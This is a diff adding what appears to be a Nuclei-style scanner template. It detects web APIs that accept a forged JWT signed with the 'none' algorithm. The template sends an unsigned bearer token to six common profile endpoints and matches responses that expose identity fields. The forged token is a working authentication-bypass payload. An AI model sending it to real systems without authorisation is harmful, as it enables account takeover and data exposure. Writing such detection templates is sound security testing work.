@@ -1,0 +1,55 @@
+id: jwt-none-algorithm-accepted
+
+info:
+  name: JWT "none" Algorithm Accepted
+  author: pentester
+  severity: critical
+  description: Detects endpoints that accept forged JWTs with the "none" algorithm.
+  reference:
+    - https://portswigger.net/web-security/jwt/algorithm-confusion
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N
+    cvss-score: 9.1
+    cwe-id: CWE-347
+  tags: jwt,auth,bypass,critical
+  metadata:
+    max-request: 6
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/api/v1/me"
+      - "{{BaseURL}}/api/user"
+      - "{{BaseURL}}/api/profile"
+      - "{{BaseURL}}/me"
+      - "{{BaseURL}}/userinfo"
+      - "{{BaseURL}}/api/whoami"
+
+    headers:
+      Authorization: "Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4gRG9lIiwiaWF0IjoxNTE2MjM5MDIyfQ."
+      User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"
+
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        part: body
+        words:
+          - '"email"'
+          - '"username"'
+          - '"sub"'
+          - '"id"'
+        condition: or
+
+      - type: word
+        part: body
+        words:
+          - '"error"'
+          - '"unauthorized"'
+          - '"invalid token"'
+        negative: true
